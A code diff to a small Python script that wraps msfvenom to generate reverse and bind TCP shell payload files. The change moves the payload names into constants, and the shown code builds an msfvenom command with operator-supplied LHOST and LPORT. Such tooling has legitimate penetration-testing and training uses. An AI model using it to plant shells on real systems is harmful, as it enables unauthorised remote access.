@@ -11,6 +11,9 @@ import subprocess
 
 __version__ = "0.1.0"
 
+SHELL_REVERSE_TCP = "shell_reverse_tcp"
+SHELL_BIND_TCP = "shell_bind_tcp"
+
 
 def user_choice(options, prompt):
     """Return a zero-based menu index or the number entered for a numeric prompt."""
@@ -96,7 +99,7 @@ def main():
         architecture = ""
 
     # Step 3: Choose payload type.
-    options = ["shell_reverse_tcp", "shell_bind_tcp"]
+    options = [SHELL_REVERSE_TCP, SHELL_BIND_TCP]
     choice = user_choice(options, "Enter your choice: ")
     payload = options[choice]
 
@@ -129,7 +132,7 @@ def main():
     print("Generating shell...")
 
     # Execute the command to generate the payload file.
-    if payload == "shell_reverse_tcp":
+    if payload == SHELL_REVERSE_TCP:
         command_debug = f"msfvenom -p {operating_system}{architecture}{payload} LHOST={ip} LPORT={port} -f {file_format} > shell.{file_format}"
         command = [
             "msfvenom",
